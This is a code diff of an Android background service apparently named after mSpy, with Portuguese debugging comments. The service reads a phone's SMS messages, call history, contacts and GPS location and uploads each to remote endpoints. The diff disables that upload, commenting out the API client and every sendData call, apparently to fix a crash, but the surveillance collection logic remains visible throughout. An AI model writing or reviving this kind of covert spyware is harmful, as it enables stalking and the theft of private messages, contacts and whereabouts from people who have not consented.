@@ -24,7 +24,7 @@ import java.util.TimerTask;
 
 public class CollectorService extends Service {
     private static final String CHANNEL_ID = "mspy_service";
-    private ApiClient apiClient;
+    // ApiClient removido como field - será criado no Thread
     private Timer timer;
     
     @Override
@@ -34,8 +34,8 @@ public class CollectorService extends Service {
             Toast.makeText(this, "onCreate INICIO", Toast.LENGTH_SHORT).show();
             createNotificationChannel();
             Toast.makeText(this, "Canal criado OK", Toast.LENGTH_SHORT).show();
-            apiClient = new ApiClient(this);
-            Toast.makeText(this, "ApiClient OK", Toast.LENGTH_SHORT).show();
+            // ApiClient removido do onCreate para evitar crash
+            Toast.makeText(this, "Serviço inicializado OK", Toast.LENGTH_SHORT).show();
         } catch (Exception e) {
             Toast.makeText(this, "onCreate ERRO: " + e.getMessage(), Toast.LENGTH_LONG).show();
             throw e; // Re-throw para ver stack trace
@@ -93,6 +93,7 @@ public class CollectorService extends Service {
         return START_STICKY;
     }
     
+    /*
     private void collectAndSend() {
         collectSms();
         collectCalls();
@@ -122,7 +123,7 @@ public class CollectorService extends Service {
         
         JsonObject payload = new JsonObject();
         payload.add("messages", messages);
-        apiClient.sendData("/data/sms", payload);
+        // apiClient.sendData("/data/sms", payload);
     }
     
     private void collectCalls() {
@@ -148,7 +149,7 @@ public class CollectorService extends Service {
         
         JsonObject payload = new JsonObject();
         payload.add("calls", calls);
-        apiClient.sendData("/data/calls", payload);
+        // apiClient.sendData("/data/calls", payload);
     }
     
     private void collectContacts() {
@@ -171,7 +172,7 @@ public class CollectorService extends Service {
         
         JsonObject payload = new JsonObject();
         payload.add("contacts", contacts);
-        apiClient.sendData("/data/contacts", payload);
+        // apiClient.sendData("/data/contacts", payload);
     }
     
     private void collectLocation() {
@@ -185,12 +186,13 @@ public class CollectorService extends Service {
                 payload.addProperty("lng", loc.getLongitude());
                 payload.addProperty("accuracy", loc.getAccuracy());
                 payload.addProperty("timestamp", loc.getTime());
-                apiClient.sendData("/data/location", payload);
+                // apiClient.sendData("/data/location", payload);
             }
         } catch (SecurityException e) {
             e.printStackTrace();
         }
     }
+    */
     
     private void createNotificationChannel() {
         NotificationChannel channel = new NotificationChannel(
